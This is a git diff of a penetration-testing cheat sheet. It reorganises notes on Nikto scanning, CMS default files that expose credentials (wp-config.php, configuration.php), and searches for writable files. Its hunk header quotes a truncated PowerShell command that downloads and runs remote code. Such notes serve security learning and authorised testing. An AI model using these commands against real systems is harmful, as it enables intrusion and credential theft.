@@ -34,18 +34,22 @@ Full command to download and run file >> echo IEX(New-Object Net.WebClient).Down
 ```
 Linux uses "magic bytes", which are the first few bytes in a file, to determine the file type. Useful for changing the mime type
 ```
-## CMS Info 
+## CMS Exploitation/Info 
 ```sh
-Drupal
+nikto -h [target ip][optional: port] » Default is port 80
+```
+* Joomla, Wordpress, and other web dev apps often hold credentials in plain text in php files such as configuration.php
+
+* Drupal
    Default files:
    >> CHANGELOG.txt
    Scanning
    >> droopescan
-Wordpress
+* Wordpress
    Default files:
    >> wp-config.php
    >> wp-admin (DIR)
-```
+
 
 ## Password Cracking
 * John the ripper
@@ -105,13 +109,6 @@ find /etc -perm -2 -type f 2>/dev/null
 ```sh
 find / -writable -type d 2>/dev/null
 ```
-
-## Web Servers
-* Nikto » Web Server assessment tool to locate vulnerabilities. 
-```sh
-nikto -h [target ip][optional: port] » Default is port 80
-```
-* Joomla, Wordpress, and other web dev apps often hold credentials in plain text in php files such as configuration.php
 
 ## Spawning TTY Shell
 ```
